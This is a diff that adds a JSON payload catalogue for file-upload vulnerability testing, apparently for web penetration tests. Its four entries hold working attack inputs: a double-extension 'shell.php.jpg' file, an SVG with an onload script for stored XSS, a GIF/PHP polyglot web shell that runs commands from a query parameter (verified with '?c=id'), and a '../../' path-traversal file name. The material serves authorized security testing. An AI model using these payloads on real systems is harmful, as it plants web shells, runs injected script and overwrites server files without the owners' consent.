@@ -1,0 +1,42 @@
+[
+  {
+    "bug_class": "upload",
+    "context": "image upload extension",
+    "tech": "php",
+    "waf": "none",
+    "payload": "shell.php.jpg",
+    "encoding": "none",
+    "expected_signal": "uploaded file processed as server-side script",
+    "verify": "upload then request file; confirm server executes, not plain text"
+  },
+  {
+    "bug_class": "upload",
+    "context": "svg active content",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"alert(1)\"/>",
+    "encoding": "none",
+    "expected_signal": "stored XSS when asset rendered",
+    "verify": "fetch uploaded asset URL via browser"
+  },
+  {
+    "bug_class": "upload",
+    "context": "content-type spoof",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "GIF89a;<?php system($_GET['c']); ?>",
+    "encoding": "none",
+    "expected_signal": "polyglot accepted and executed",
+    "verify": "upload with image content-type then fetch with ?c=id"
+  },
+  {
+    "bug_class": "upload",
+    "context": "path traversal filename",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "../../avatar.png",
+    "encoding": "none",
+    "expected_signal": "write outside intended directory",
+    "verify": "fetch overwritten path in scope; keep low volume"
+  }
+]
